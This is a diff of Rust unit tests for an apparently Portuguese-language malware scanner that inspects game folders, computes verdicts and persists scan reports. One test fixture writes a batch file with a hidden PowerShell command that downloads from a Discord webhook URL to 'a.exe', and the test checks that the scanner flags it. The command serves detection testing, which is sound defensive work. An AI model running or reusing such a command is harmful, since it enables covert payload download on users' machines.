+        let high = vec![Finding::new(
+            "ativacao",
+            Severity::High,
+            "r",
+            "t",
+            "d",
+            None,
+        )];
+        assert_eq!(
+            compute_verdict(&high, true, false, false, 0, 0, 0, 0, 0).0,
+            Verdict::Suspeito
+        );
+        assert_eq!(
+            compute_verdict(&none, true, false, false, 0, 0, 0, 0, 0).0,
+            Verdict::Limpo
+        );
+        assert_eq!(
+            compute_verdict(&none, false, false, true, 0, 0, 0, 1, 0).0,
+            Verdict::Suspeito
+        );
+        assert_eq!(
+            compute_verdict(&none, false, false, false, 0, 0, 0, 0, 0).0,
+            Verdict::Inconclusivo
+        );
+        assert_eq!(
+            compute_verdict(&none, false, false, true, 10, 10, 0, 0, 5).0,
+            Verdict::Inconclusivo
+        );
     }
 
     #[test]
@@ -886,13 +1827,42 @@ mod tests {
         assert!(list_accepted_fps(&db).is_empty());
 
         let report = ScanReport {
-            id: "scan-teste".into(), target_name: "Jogo Teste".into(), target_path: r"C:\Games\Teste".into(), kind: "pasta".into(),
-            started_at: "2026-12-17T10:00:00-03:00".into(), finished_at: "2026-12-17T10:00:05-03:00".into(), duration_ms: 5000,
-            verdict: Verdict::Suspeito, verdict_reason: "achado alto".into(),
-            inventory: InventorySummary { total_files: 2, total_bytes: 2048, hashed_files: 2, pe_files: 1, risk_files: 1, vt_queue_files: 1, ..Default::default() },
-            findings: vec![Finding::new("teste", Severity::High, "r", "Achado teste", "detalhe", Some(Path::new(r"C:\Games\Teste\x.exe")))],
-            vt_results: vec![], vt_pending_quota: 0, vt_errors: vec![], vt_key_present: false,
-            defender: None, dependencies: None, network: None, notes: vec!["nota".into()],
+            id: "scan-teste".into(),
+            target_name: "Jogo Teste".into(),
+            target_path: r"C:\Games\Teste".into(),
+            kind: "pasta".into(),
+            started_at: "2026-12-17T10:00:00-03:00".into(),
+            finished_at: "2026-12-17T10:00:05-03:00".into(),
+            duration_ms: 5000,
+            verdict: Verdict::Suspeito,
+            verdict_reason: "achado alto".into(),
+            inventory: InventorySummary {
+                total_files: 2,
+                total_bytes: 2048,
+                hashed_files: 2,
+                pe_files: 1,
+                risk_files: 1,
+                vt_queue_files: 1,
+                ..Default::default()
+            },
+            findings: vec![Finding::new(
+                "teste",
+                Severity::High,
+                "r",
+                "Achado teste",
+                "detalhe",
+                Some(Path::new(r"C:\Games\Teste\x.exe")),
+            )],
+            vt_results: vec![],
+            vt_pending_quota: 0,
+            vt_errors: vec![],
+            vt_key_present: false,
+            vt_checked: 0,
+            vt_queue: 0,
+            defender: None,
+            dependencies: None,
+            network: None,
+            notes: vec!["nota".into()],
         };
         let (json_p, md_p) = persist_report(&report, &db, &reports).unwrap();
         assert!(json_p.exists() && md_p.exists());
@@ -900,9 +1870,121 @@ mod tests {
         assert!(md.contains("Suspeito") && md.contains("Achado teste"));
         let rows = list_scans(&db, 10);
         assert_eq!(rows.len(), 1);
-        assert_eq!(latest_scan_for(&db, r"c:\games\teste").unwrap().id, "scan-teste");
-        let loaded: ScanReport = serde_json::from_str(&get_scan_report(&db, "scan-teste").unwrap()).unwrap();
+        assert_eq!(
+            latest_scan_for(&db, r"c:\games\teste").unwrap().id,
+            "scan-teste"
+        );
+        let loaded: ScanReport =
+            serde_json::from_str(&get_scan_report(&db, "scan-teste").unwrap()).unwrap();
         assert_eq!(loaded.inventory.total_files, 2);
+        let _ = std::fs::remove_dir_all(&root);
+    }
+
+    #[test]
+    fn game_scan_pipeline_offline_marks_suspect_and_persists() {
+        let root = tmp("gamepipe");
+        let game = root.join("JogoTeste");
+        std::fs::create_dir_all(&game).unwrap();
+        std::fs::write(game.join("jogo.exe"), fake_pe()).unwrap();
+        std::fs::write(game.join("leia.txt"), b"texto").unwrap();
+        std::fs::write(game.join("Ativar.bat"),
+            "powershell -w hidden -c \"Invoke-WebRequest https://discord.com/api/webhooks/1/x -OutFile a.exe\"").unwrap();
+        let cfg = Config::new(None, Some(root.join("cfg.json")));
+        let opts = GameScanOptions {
+            run_defender: false,
+            defender_detect_only: true,
+            run_vt: false,
+            run_deps: true,
+            verify_authenticode: false,
+        };
+        let db = root.join("scans.db");
+        let reports = root.join("reports");
+        let out = run_game_scan_into(
+            &cfg,
+            "Jogo Teste",
+            &game,
+            &opts,
+            &db,
+            &reports,
+            None,
+            &mut |_, _, _| {},
+            &mut |_| {},
+        )
+        .unwrap();
+        assert_eq!(
+            out.report.verdict,
+            Verdict::Suspeito,
+            "motivo: {}",
+            out.report.verdict_reason
+        );
+        assert!(out
+            .report
+            .findings
+            .iter()
+            .any(|f| f.rule == "exfil_webhook" && f.severity == Severity::High));
+        assert!(out
+            .report
+            .findings
+            .iter()
+            .any(|f| f.rule == "download_remote"));
+        assert!(out.report.dependencies.is_some());
+        assert_eq!(out.report.inventory.total_files, 3);
+        assert_eq!(out.report.inventory.scripts, 1);
+        assert!(out
+            .json_path
+            .as_ref()
+            .map(|p| Path::new(p).exists())
+            .unwrap_or(false));
+        assert!(out
+            .md_path
+            .as_ref()
+            .map(|p| Path::new(p).exists())
+            .unwrap_or(false));
+        assert_eq!(list_scans(&db, 5).len(), 1);
+        assert!(out
+            .report
+            .notes
+            .iter()
+            .any(|n| n.contains("Defender não executado")));
+        assert!(out
+            .report
+            .notes
+            .iter()
+            .any(|n| n.contains("VirusTotal desabilitada")));
+        // Com todos os achados altos aceitos como FP, o veredito deixa de ser Suspeito (sem cobertura -> Inconclusivo)
+        for f in out
+            .report
+            .findings
+            .iter()
+            .filter(|f| f.severity >= Severity::High)
+        {
+            if let Some(h) = &f.hash {
+                accept_fp(&db, h, "teste").unwrap();
+            }
+        }
+        let out2 = run_game_scan_into(
+            &cfg,
+            "Jogo Teste",
+            &game,
+            &opts,
+            &db,
+            &reports,
+            None,
+            &mut |_, _, _| {},
+            &mut |_| {},
+        )
+        .unwrap();
+        assert_eq!(
+            out2.report.verdict,
+            Verdict::Inconclusivo,
+            "motivo: {}",
+            out2.report.verdict_reason
+        );
+        assert!(out2
+            .report
+            .findings
+            .iter()
+            .all(|f| f.accepted || f.severity < Severity::High));
         let _ = std::fs::remove_dir_all(&root);
     }
 }
